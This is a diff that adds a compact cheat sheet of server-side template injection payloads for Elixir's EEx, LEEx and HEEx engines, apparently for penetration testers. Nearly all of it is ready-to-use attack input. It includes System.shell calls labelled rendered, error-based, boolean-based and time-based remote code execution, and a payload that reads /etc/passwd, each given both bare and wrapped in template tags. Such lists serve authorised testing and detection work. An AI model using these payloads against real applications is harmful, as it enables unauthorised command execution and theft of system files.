@@ -1,0 +1,14 @@
+Generic code injection payloads work for many Elixir-based template engines, such as EEx, LEEx and HEEx.
+By default, only EEx can render templates from string, but it is possible to use LEEx and HEEx as replacement engines for EEx.
+To use these payloads, wrap them in the appropriate tag.
+elem(System.shell("id"), 0) # Rendered RCE
+[1, 2][elem(System.shell("id"), 0)] # Error-Based RCE
+1/((elem(System.shell("id"), 1) == 0)&&1||0) # Boolean-Based RCE
+elem(System.shell("id && sleep 5"), 0) # Time-Based RCE
+[Official website](https://hexdocs.pm/eex/1.19.5/EEx.html)
+<%= 7 * 7 %>
+<%= File.read!("/etc/passwd") %>
+<%= elem(System.shell("id"), 0) %> # Rendered RCE
+<%= [1, 2][elem(System.shell("id"), 0)] %> # Error-Based RCE
+<%= 1/((elem(System.shell("id"), 1) == 0)&&1||0) %> # Boolean-Based RCE
+<%= elem(System.shell("id && sleep 5"), 0) %> # Time-Based RCE
